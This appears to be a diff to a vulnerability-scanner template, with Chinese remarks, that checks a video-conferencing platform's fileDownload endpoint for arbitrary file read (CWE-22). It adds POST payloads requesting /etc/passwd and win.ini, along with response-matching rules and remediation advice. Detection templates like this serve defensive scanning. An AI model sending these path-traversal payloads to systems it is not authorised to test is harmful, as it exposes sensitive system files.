@@ -7,23 +7,32 @@ Enabled: true
 Level: medium
 RequestConfigs:
   - Method: POST
-    Url: '/fileDownload?action=downloadBackupFile'
+    Url: /fileDownload?action=downloadBackupFile
     Headers: |-
-      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 11_2_3) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.90 Safari/537.36 Edg/89.0.774.57
-      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
-    PostData: |-
-      fullPath=/etc/passwd
-    Remark: 'nuclei 语料原始请求（已归一化）'
+      Content-Type: application/x-www-form-urlencoded
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+    PostData: fullPath=$payload
+    Payloads:
+      - /etc/passwd
+      - C://Windows//win.ini
+    PayloadVar: payload
+    Remark: 备份文件下载接口，表单项 fullPath 为文件绝对路径（原模板缺少请求体，已按公开 POC 补齐）
 MatchRules:
-  - MatchType: text
-    ResponseIndex: -1
+  - MatchType: status
+    ResponseIndex: -100
+    Target: status
+    Condition: equals
+    Content: '200'
+    Logic: and
+  - MatchType: regex
+    ResponseIndex: -100
     Target: body
-    Condition: contains_any
-    Content: |-
-      root
+    Condition: match
+    Content: '(?m)^(root:[^:\s]+:\d{1,5}:\d{1,5}:|\[fonts\]|for 16-bit app support)'
+    Logic: and
 TestDepth: single-domain
 Verification: unverified
-Confidence: 75
+Confidence: 85
 Author: TestSecScan
 CweId: 'CWE-22'
 CvssScore: '6.5'
@@ -40,6 +49,8 @@ Solution: |-
   对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
 AddTime: 2026-11-14T00:00:00+08:00
 References: |-
+  https://github.com/3189676839/wike/blob/main/会捷通云视讯平台/会捷通云视讯平台fileDownload存在任意文件读取漏洞.md
+  判定依据：状态码 200 且响应体出现行首锚定的 passwd 账户行或 win.ini 段
   语料原文站内链接 https://poc.xsssql.com/index.php?aid=118337
 PocType: yaml
 PocNum: 1
